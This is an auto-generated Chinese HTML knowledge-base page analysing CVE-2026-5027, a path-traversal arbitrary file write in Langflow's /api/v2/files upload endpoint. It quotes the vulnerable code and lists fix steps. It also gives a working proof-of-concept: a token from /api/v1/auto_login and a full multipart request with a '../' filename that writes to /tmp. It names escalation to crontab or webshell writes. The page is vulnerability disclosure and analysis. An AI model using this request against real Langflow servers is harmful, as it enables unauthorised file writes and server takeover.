@@ -1,0 +1,291 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-5027 漏洞分析：Langflow 路径穿越导致任意文件写入 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-5027 漏洞分析：Langflow 路径穿越导致任意文件写入</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-04-03
+ · 作者：用户b2xCWa4Oru · <a href="https://xz.aliyun.com/news/91906" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">漏洞分析</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：CVE-2026-5027 是开源 AI 低代码开发平台 Langflow（影响版本 ≤ 1.8.4）中的高危路径穿越漏洞。Langflow 被广泛用于可视化构建 AI Agent 与 LLM 工作流应用，属于 AI Agent 基础设施的关键组件。该漏洞存在于 v2 文件上传接口 POST /api/v2/files，攻击者可构造含 ../ 序列的恶意文件名实现任意路径文件写入，进而覆盖系统关键文件、植入 Webshell 或定时任务，最终实现服务器权限接管与远程代码执行，直接威胁基于 Langflow 部署的 AI Agent 应用的安全。
+
+时间线：漏洞影响 Langflow ≤ 1.8.4 全部版本（复现验证环境为 1.8.1）；漏洞编号 CVE-2026-5027 已收录 NVD；文章发布于 2026-04-03，属于漏洞披露后的深度技术分析，并给出了修复方案。
+
+攻击原理：
+1. 认证环节缺陷：当 AUTO_LOGIN 开启时，/api/v1/auto_login 直接调用 create_user_longterm_token() 为默认 superuser 签发长期 Bearer token，攻击者可未授权获取超级用户凭证；AUTO_LOGIN 关闭时需低权限账号登录（PR:L），整体满足 AV:N 网络远程利用条件。
+2. 入口校验缺失：v2/files.py 处理上传时仅校验文件存在性、大小限制与重名处理，直接信任 multipart 中的 file.filename，未复用 v1 接口的 _get_validated_file_name() 防线（该函数会拒绝含 &#34;..&#34;、&#34;/&#34;、&#34;\\&#34; 的文件名），导致 ../ 穿越序列原样保留并传入 save_file_routine()。
+3. 存储层无兜底：local.py 中 folder_path = data_dir / flow_id、file_path = folder_path / file_name，随后 async_open(file_path, &#34;wb&#34;) 直接写入，未做路径归一化与越界校验；操作系统解析 .. 时写盘位置逃出 data_dir/flow_id 上传目录。存储根目录 data_dir 等于 settings.config_dir，越界从 config_dir 向外逐级跳转。
+4. 穿越效果：当 file_name 为 ../../../../../../etc/crontab 之类取值时，实际写入位置完全脱离上传目录约束，实现任意文件写入。
+
+攻击详情：
+- 利用条件：AV:N（网络远程可利用）、PR:L（低权限），AUTO_LOGIN 默认开启时可未授权利用，风险最高。
+- 复现流程：通过 uv 安装 langflow==1.8.1 并启动 → 请求 /api/v1/auto_login 获取 token → 构造 POST /api/v2/files 的 multipart 请求，将 filename 设为 ../../../../../../tmp/success.txt（../ 重复 9 次跳出上传目录）→ 后端无路径过滤，成功写入系统 /tmp/success.txt。
+- 危害链条：任意文件写入 → 覆盖系统关键文件 / 写入 Webshell / 写入定时任务 → 服务器权限接管与远程代码执行。
+- 修复方案：入口拦截（api/v2/files.py）+ 存储层兜底（services/storage/local.py 与 lfx/services/storage/local.py 同步修改）+ 补充测试用例。
+
+攻击特征：
+- 请求特征：multipart 文件名中包含 ../ 路径穿越序列，目标写入路径明显跳出上传目录。
+- 目标特征：Langflow ≤ 1.8.4 实例（默认 7860 端口），开启 AUTO_LOGIN 的实例可被未授权直接攻击。
+- 攻击链特征：未授权/低权限获取 token → 路径穿越任意文件写入 → Webshell 或定时任务实现驻留 → 服务器完全接管，属于典型的 AI Agent 平台基础设施遭 Web 层漏洞攻陷的攻击路径。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-21T09:45:40</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞描述
+漏洞编号
+：CVE-2026-5027
+影响组件
+：Langflow AI 低代码开发平台
+影响版本
+：≤ 1.8.4
+漏洞类型
+：路径穿越漏洞（Path Traversal）+ 任意文件写入（Arbitrary File Write）
+漏洞入口
+：
+POST /api/v2/files
+文件上传接口
+漏洞成因
+：接口在处理上传文件名
+filename
+时未做安全校验，攻击者可构造
+../
+等路径穿越序列，突破上传目录限制。
+利用条件
+：需低权限用户登录（PR:L），可通过网络远程利用（AV:N），默认开启自动登录时可未授权利用。
+危害等级
+：高危
+漏洞影响
+：攻击者可在服务器上
+任意路径写入文件
+，覆盖系统关键文件、写入 Webshell 或定时任务，最终实现服务器权限接管与远程代码执行。
+漏洞分析
+该漏洞是一个“上传文件名可控 + 本地存储层不做路径归一化/越界校验”导致的任意文件写
+当 AUTO_LOGIN 打开时，它直接调用 create_user_longterm_token() 给默认 superuser 签发 Bearer token。
+long-term token 的生成逻辑在auth/service.py，会为 superuser 生成长期 access_token
+POST /api/v2/files 的入口在 v2/files.py。/api/v2/files
+直接信任上传文件名
+这里做了“是否有文件”“大小限制”“重名处理”，但没有对file.filename 做任何路径安全校验。
+if not file_name:
+    file_name = file.filename
+
+await storage_service.save_file(
+    flow_id=str(current_user.id),
+    file_name=file_name,
+    data=file_content,
+    append=append,
+)
+这里的 file.filename 就是 multipart 里的文件名，攻击者可控。
+问题点是：这里没有像 v1 那样先做“不能含 ..、/、
+\\
+”的校验。
+new_filename = file.filename 后只是做重名处理，没有做路径安全处理，所以 ../ 仍然会保留下来。
+危险的是 save_file_routine()：当 file_name 没被安全化时，它把文件名直接传给 storage_service.save_file(...)。
+本地存储实现位于 local.py。核心逻辑就是：
+folder_path = self.data_dir / flow_id
+file_path = folder_path / file_name
+然后直接 async_open(..., &#34;wb&#34;) 写入。
+folder_path = self.data_dir / flow_id
+await folder_path.mkdir(parents=True, exist_ok=True)
+file_path = folder_path / file_name
+
+mode = &#34;ab&#34; if append else &#34;wb&#34;
+async with async_open(str(file_path), mode) as f:
+    await f.write(data)
+存储根目录 data_dir 来自 storage/service.py，直接等于 settings_service.settings.config_dir。也就是说，越界是从 config_dir/
+/ 往外跳。为什么会发生路径穿越这就是漏洞落点。
+file_name 如果是 ../../../../etc/crontab 这种值，file_path 就会变成一个带父目录跳转的路径；操作系统在实际打开文件时会解析这些 ..，于是写盘位置就能逃出 self.data_dir / flow_id。
+其实有做校验,但这个 ValidatedFileName 主要被 v1 下载/删除类接口用了，v2 上传接口没接上，所以防线断了。
+def _get_validated_file_name(file_name: str = Path()) -&gt; str:
+    if &#34;..&#34; in file_name or &#34;/&#34; in file_name or &#34;\\&#34; in file_name:
+        raise HTTPException(
+            status_code=400,
+            detail=&#34;Invalid file name. Use a simple file name without directory paths or &#39;..&#39;.&#34;,
+        )
+    return file_name
+漏洞复现
+uv venv
+source .venv/bin/activate
+uv pip install langflow==1.8.1
+langflow run
+先通过/api/v1/auto_login拿到token，未授权攻击
+路径穿越写文件
+请求方法
+POST /api/v2/files HTTP/1.1
+请求头
+Host: 127.0.0.1:7860
+Authorization: token
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryTest123
+Connection: close
+请求体
+------WebKitFormBoundaryTest123
+Content-Disposition: form-data; name=&#34;flow_id&#34;
+
+test
+------WebKitFormBoundaryTest123
+Content-Disposition: form-data; name=&#34;file&#34;; filename=&#34;../../../../../../tmp/success.txt&#34;
+Content-Type: text/plain
+
+CVE-2026-5027 漏洞测试成功
+------WebKitFormBoundaryTest123--
+filename=&#34;../../../../../../tmp/success.txt&#34;
+../
+* 9 次 → 跳出上传目录
+直接写到
+系统 /tmp/ 目录
+后端
+没有过滤路径
+→ 任意文件写入
+漏洞修复
+1先改 api/v2/files.py 做入口拦截
+2再改 services/storage/local.py 做存储层兜底
+3同步改 lfx/services/storage/local.py
+4最后补测试
+参考文章
+NVD - CVE-2026-5027</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
